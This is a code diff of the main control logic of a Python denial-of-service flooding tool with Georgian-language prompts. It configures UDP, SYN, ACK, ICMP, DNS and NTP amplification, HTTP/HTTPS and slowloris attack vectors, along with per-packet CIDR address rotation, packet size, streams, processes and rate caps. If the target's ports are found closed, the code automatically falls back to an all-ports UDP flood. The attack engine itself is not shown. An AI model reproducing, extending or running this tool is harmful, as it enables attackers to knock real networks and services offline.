+        port = t.port
+
+    if not resolve(t):
+        return
+    if t.addrs:
+        print(c("  CIDR: %d მისამართი, ყოველ პაკეტზე სხვა მისამართი"
+                % len(t.addrs), DIM))
+
+    # port prompt
+    if port is None and not (t.addrs) and interactive:
+        v = ask(c(" პორტი [Enter = ყველა 65535]: ", CYAN), "")
+        try:
+            port = int(v)
+        except ValueError:
+            port = None
+        if port is not None and not (1 <= port <= 65535):
+            print(c("  პორტი არასწორია — ყველა პორტი.", DIM))
+            port = None
+    print(c(PORT_LEGEND, DIM))
+
+    # help panel
+    nlines = HELP_PANEL.count("\n")
+    if interactive:
+        print(HELP_PANEL)
+
+    # vector
+    vector = args.vector
+    if not vector and interactive:
+        sug = suggest_vector(port or 0)
+        v = ask(c(" ვექტორი [Enter = %s]: " % sug, CYAN), "")
+        vector = v or sug
+        if vector not in ("udp", "udp-all", "syn", "ack", "icmp",
+                          "dns", "ntp", "http", "https", "slowloris"):
+            vector = sug
+        clear_lines(nlines + 1)
+    if not vector:
+        vector = "udp-all" if port is None else suggest_vector(port or 0)
+
+    # tls mapping
+    if args.tls == "on" and vector == "http":
+        vector = "https"
+    elif args.tls == "off" and vector == "https":
+        vector = "http"
+
+    if vector in L7_VECTORS and port is None:
+        port = 80
+        print(c("  L7-ს პორტი სჭირდება — 80.", DIM))
+    if vector in AMP_VECTORS and t.family == socket.AF_INET6 \
+            and not args.amp_target:
+        print(c("  amp direct-ზე გადადის (IPv6).", DIM))
+
+    # size / streams / processes
+    default_streams = 16 if vector in L7_VECTORS else min(CORES, 16)
+    if vector in L7_VECTORS and vector != "slowloris":
+        default_streams = 4
+    if vector == "slowloris":
+        default_streams = 64
+        default_procs = 1
+    else:
+        default_procs = min(CORES, 8)
+    size = args.size
+    if size is None and interactive and not skip_prompts:
+        size = ask_int(c(" პაკეტის ზომა, bytes [Enter = %d]: " % MTU, CYAN),
+                       MTU, 16, MAX_SIZE)
+    if size is None:
+        size = MTU
+    if vector in AMP_VECTORS:
+        size = 232 if vector == "ntp" else 40
+    if vector in ("icmp",):
+        size = min(size, 600)
+
+    streams = args.threads or args.pool
+    if streams is None and not skip_prompts:
+        streams = ask_int(c(" ნაკადები პროცესზე [Enter = %d]: "
+                             % default_streams, CYAN), default_streams, 1, 256)
+    if streams is None:
+        streams = default_streams
+
+    processes = args.processes
+    if processes is None and not skip_prompts:
+        processes = ask_int(c(" პროცესები [Enter = %d]: " % default_procs,
+                              CYAN), default_procs, 1, 32)
+    if processes is None:
+        processes = default_procs
+
+    kpps = args.kpps
+
+    # probe
+    if not t.addrs:
+        probe = run_probe(t, port)
+        if args.probe_only:
+            return
+        if not probe and vector not in ("udp", "udp-all", "slowloris") \
+                and vector not in RAW_VECTORS:
+            print(c("  ყველა დახურულია — L7/Raw კი მუშაობს, მაგრამ "
+                    "UDP ყველა-პორტზე ეფექტური არის.", DIM))
+        if not probe and port is not None and vector in ("udp", "syn", "ack",
+                                                          "icmp"):
+            print(c("  ყველა პორტი დახურულია — გადადიყენ ყველა-პორტზე "
+                    "(udp-all).", CYAN))
+            if skip_prompts:
+                vector = "udp-all"
+                port = None
+            else:
+                v = ask(c("  გადავიდე ყველა-პორტზე? [Enter = კი] ", CYAN),
+                        "y")
+                if v.lower() not in ("n", "no"):
+                    vector = "udp-all"
+                    port = None
+
+    print()
+    print(c("  ── შეჯამება ─────────────────────────────", BOLD))
+    print("  target   : %s%s" % (
+        t.label, ":port" if port is None else ""))
+    print("  address  : %s:%s" % (t.addr, port if port else "all"))
+    print("  vector   : %s" % vector)
+    print("  size     : %d B" % size)
+    print("  engines  : %d proc × %d streams" % (processes, streams))
+    if kpps:
+        print("  cap      : %d kpps ≈ %d Mbit/s" % (kpps, kpps * 12))
+    if vector in RAW_VECTORS and not raw_available():
+        print(c("  WARNING: raw მოუწვდომელია — UDP-ზე გადავა. "
+                "run as Administrator.", CYAN))
+    print(c("  Ctrl+C — გაჩერება", DIM))
+    print()
+
+    if skip_prompts:
+        go = "y"
+    else:
+        go = ask(c("  დაიწყებ? [Enter = კი] ", CYAN), "y")
+        if go.lower() in ("n", "no"):
+            print(c("  გაუქმებულია.", DIM))
+            return
+
+    cursor_hide()
     try:
-        tgt = parse_target(a.ip, a.port)
-    except TargetError as e:
-        print(f"   {ERRC}!{RESET} {WHITE}{e}{RESET}")
-        print(f"   {DARK}accepts: 1.2.3.4 · example.com · 1.2.3.4:80 · "
-              f"::1 · [::1]:80 · 10.0.0.0/24{RESET}\n")
-        return
-
-    if a.probe_only:
-        row("target", tgt["ips"][0], ACC2)
-        openp = show_probe(
-            tgt["ips"][0],
-            probe(tgt["ips"][0], tgt["family"], ports=probe_ports(tgt["port"])),
-            tgt["port"],
-        )
-        print(f"\n   {DARK}{len(openp)} open of {len(COMMON_PORTS)} checked{RESET}\n")
-        return
-
-    cfg = {
-        "target": tgt,
-        "size": max(16, min(a.size, 65507)),
-        "procs": max(1, min(a.procs, cores * 4)),
-        "socks": max(1, min(a.socks, 64)),
-        "time": a.time,
-        "closed": False,
-        "probe_line": None,
-    }
-
-    if not a.no_probe and tgt["family"] == socket.AF_INET and not tgt["cidr"]:
-        openp = show_probe(
-            tgt["ips"][0],
-            probe(tgt["ips"][0], tgt["family"], ports=probe_ports(tgt["port"])),
-            tgt["port"],
-        )
-        if tgt["port"] is not None and tgt["port"] not in openp:
-            cfg["closed"] = True
-        if not openp and tgt["port"] is None:
-            print(f"   {WARNC}!{RESET} {DARK}nothing open — all-ports UDP it is{RESET}")
-        cfg["probe_line"] = (f"{len(openp)} open of {len(COMMON_PORTS)}",
-                             WARNC if not openp else OKC)
-
-    run(cfg)
+        run(args, t, vector, port, size, streams, processes, kpps,
+            args.timeout, args.amp_target)
+    finally:
+        cursor_show()
+    print()
 
 
 if __name__ == "__main__":
     try:
         main()
     except KeyboardInterrupt:
-        print(f"\n  {DARK}aborted{RESET}\n")
+        cursor_show()
+        print()
+    except (EOFError, OSError):
+        cursor_show()
+        print()
